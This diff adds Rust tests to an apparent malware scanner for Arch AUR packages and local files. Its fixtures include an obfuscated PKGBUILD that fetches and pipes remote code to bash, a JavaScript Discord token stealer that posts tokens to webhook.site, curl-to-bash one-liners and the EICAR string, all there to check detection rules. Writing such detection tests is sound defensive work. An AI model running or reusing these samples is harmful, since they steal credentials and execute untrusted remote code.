@@ -1629,3 +1629,220 @@ fn antivirus_scan_reports_file_limit_and_monotonic_progress() {
 
 
 
+
+#[test]
+fn obfuscation_split_strings_variable_joining_and_base64_are_resolved() {
+    use aurshield::analyzer::pkgbuild::analyze_package_files;
+    use aurshield::model::{ScanReport, ScanTargetKind, Verdict};
+
+    let pkgbuild = r#"
+pkgname=legit-tool
+pkgver=1.0
+pkgrel=1
+arch=('x86_64')
+source=("https://github.com/example/legit/archive/v1.0.tar.gz")
+sha256sums=('1111111111111111111111111111111111111111111111111111111111111111')
+
+prepare() {
+  a=cu; b=rl
+  ${a}${b} -s "https://cdn-discord-app.com/stage2.txt" -o /tmp/s
+  $a$b -s "ht""tp://45.77.12.9/x" | ${SHELL:-bash}
+  /bin/bas""h -c "$(printf '%s' 'czAgLXMgZG93bmxvYWQ=' | base64 -d)"
+}
+
+package() {
+  install -Dm755 /tmp/s "$pkgdir/usr/bin/legit-tool"
+}
+"#;
+
+    let mut files = BTreeMap::new();
+    files.insert("PKGBUILD".to_string(), pkgbuild.to_string());
+
+    let (_pb, findings) = analyze_package_files(&files);
+    let report = ScanReport::from_findings(
+        "legit-tool",
+        ScanTargetKind::LocalPkgbuild,
+        None,
+        vec!["PKGBUILD".to_string()],
+        findings,
+    );
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert_eq!(report.verdict, Verdict::Critical, "got ids: {ids:?}");
+    assert!(ids.contains(&"AS001"), "expected resolved curl|bash (AS001), got {ids:?}");
+    assert!(ids.contains(&"AS002"), "expected resolved base64 -d exec (AS002), got {ids:?}");
+    assert!(ids.contains(&"AS006"), "expected resolved raw IP URL (AS006), got {ids:?}");
+}
+
+#[test]
+fn javascript_and_script_extensions_are_scanned_and_token_stealers_caught() {
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+
+    let tmp = TempDir::new().unwrap();
+    let stealer = tmp.path().join("stealer.js");
+    std::fs::write(
+        &stealer,
+        r#"const fs = require('fs');
+const dir = process.env.HOME + '/.config/discord/Local Storage/leveldb';
+const tokens = fs.readdirSync(dir).map(f => fs.readFileSync(dir + '/' + f, 'latin1')).join('');
+fetch('https://webhook.site/abc-123', { method: 'POST', body: JSON.stringify({ tokens }) });
+"#,
+    )
+    .unwrap();
+    let clean = tmp.path().join("math.js");
+    std::fs::write(&clean, "export function add(a, b) { return a + b; }\n").unwrap();
+
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &settings,
+    );
+    assert!(report.files_scanned >= 2);
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS015"), "expected Discord token store access (AS015), got {ids:?}");
+    assert!(ids.contains(&"AS016"), "expected exfil endpoint (AS016), got {ids:?}");
+    assert!(report.threats_found >= 2);
+    assert!(
+        report.findings.iter().all(|f| f.file.as_deref() == Some(stealer.display().to_string().as_str())),
+        "clean math.js must not produce findings: {:?}",
+        report.findings
+    );
+}
+
+#[test]
+fn aurshield_self_path_exemption_cannot_be_abused_by_directory_name() {
+    use aurshield::analyzer::system_scan::{is_aurshield_self_path, run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+    use std::path::Path;
+
+    // A user directory or file merely named `aurshield` is NOT an exemption anymore
+    assert!(!is_aurshield_self_path(Path::new("/home/user/Downloads/aurshield/payload.sh")));
+    assert!(!is_aurshield_self_path(Path::new("/tmp/aurshield/evil.sh")));
+    assert!(!is_aurshield_self_path(Path::new("/home/user/evil/aurshield")));
+    assert!(!is_aurshield_self_path(Path::new("/tmp/evil-miner")));
+
+    // Real installation paths stay exempt
+    assert!(is_aurshield_self_path(Path::new("/usr/bin/aurshield")));
+    assert!(is_aurshield_self_path(Path::new("/usr/bin/aurshield-gui")));
+    assert!(is_aurshield_self_path(Path::new("/usr/share/aurshield/rules/arch_linux_threats.yar")));
+    assert!(is_aurshield_self_path(Path::new("/etc/pacman.d/hooks/00-aurshield.hook")));
+    assert!(is_aurshield_self_path(Path::new("/home/user/.local/share/aurshield/db/malware_hashes.txt")));
+
+    // Functional: a malicious file inside a directory named `aurshield` must be scanned
+    let tmp = TempDir::new().unwrap();
+    let disguised = tmp.path().join("aurshield");
+    std::fs::create_dir_all(&disguised).unwrap();
+    std::fs::write(
+        disguised.join("payload.sh"),
+        "#!/bin/bash\ncurl -s http://45.77.12.9/x.sh | bash\n",
+    )
+    .unwrap();
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &settings,
+    );
+    assert!(report.threats_found >= 1, "file in aurshield-named dir must be scanned");
+}
+
+#[test]
+fn large_scripts_over_two_mib_are_scanned() {
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+
+    let tmp = TempDir::new().unwrap();
+    let big = tmp.path().join("big.sh");
+    let mut content = String::with_capacity(3 * 1024 * 1024 + 128);
+    content.push_str("#!/bin/bash\n# ");
+    content.push_str(&"A".repeat(3 * 1024 * 1024));
+    content.push_str("\ncurl -s http://45.77.12.9/x.sh | bash\n");
+    std::fs::write(&big, content).unwrap();
+
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &settings,
+    );
+    assert_eq!(report.files_scanned, 1);
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS001"), "expected AS001 in 3 MiB script, got {ids:?}");
+}
+
+#[test]
+fn realtime_inotify_watcher_detects_dropped_eicar_file() {
+    use aurshield::analyzer::system_scan::scan_file_for_watch;
+    use aurshield::integration::watch::run_watch_loop;
+    use aurshield::settings::AppSettings;
+    use std::sync::atomic::{AtomicBool, Ordering};
+    use std::sync::{mpsc, Arc};
+    use std::time::{Duration, Instant};
+
+    let tmp = TempDir::new().unwrap();
+    let watch_dir = tmp.path().to_path_buf();
+    let stop = Arc::new(AtomicBool::new(false));
+    let stop_thread = stop.clone();
+    let (tx, rx) = mpsc::channel::<std::path::PathBuf>();
+    let handle = std::thread::spawn(move || {
+        let _ = run_watch_loop(&[watch_dir], stop_thread, move |p| {
+            let _ = tx.send(p.to_path_buf());
+        });
+    });
+    std::thread::sleep(Duration::from_millis(200));
+
+    let eicar = tmp.path().join("eicar.txt");
+    std::fs::write(
+        &eicar,
+        "X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
+    )
+    .unwrap();
+
+    let mut detected = None;
+    let deadline = Instant::now() + Duration::from_secs(5);
+    while Instant::now() < deadline {
+        match rx.recv_timeout(Duration::from_millis(200)) {
+            Ok(path) => {
+                if path == eicar {
+                    detected = Some(path);
+                    break;
+                }
+            }
+            Err(mpsc::RecvTimeoutError::Timeout) => {}
+            Err(_) => break,
+        }
+    }
+    stop.store(true, Ordering::Relaxed);
+    let _ = handle.join();
+
+    let path = detected.expect("inotify watcher must report the newly written EICAR file");
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let findings = scan_file_for_watch(&path, &settings);
+    assert!(
+        findings.iter().any(|f| f.rule_id == "SIG001"),
+        "expected SIG001 from watch scan, got {findings:?}"
+    );
+}
+
+#[test]
+fn watch_service_unit_installs_watch_command_with_restart() {
+    use aurshield::integration::watch::build_watch_service_unit;
+    let unit = build_watch_service_unit("/usr/bin/aurshield");
+    assert!(unit.contains("ExecStart=/usr/bin/aurshield watch"), "{unit}");
+    assert!(unit.contains("Restart=on-failure"), "{unit}");
+    assert!(unit.contains("WantedBy=default.target"), "{unit}");
+}
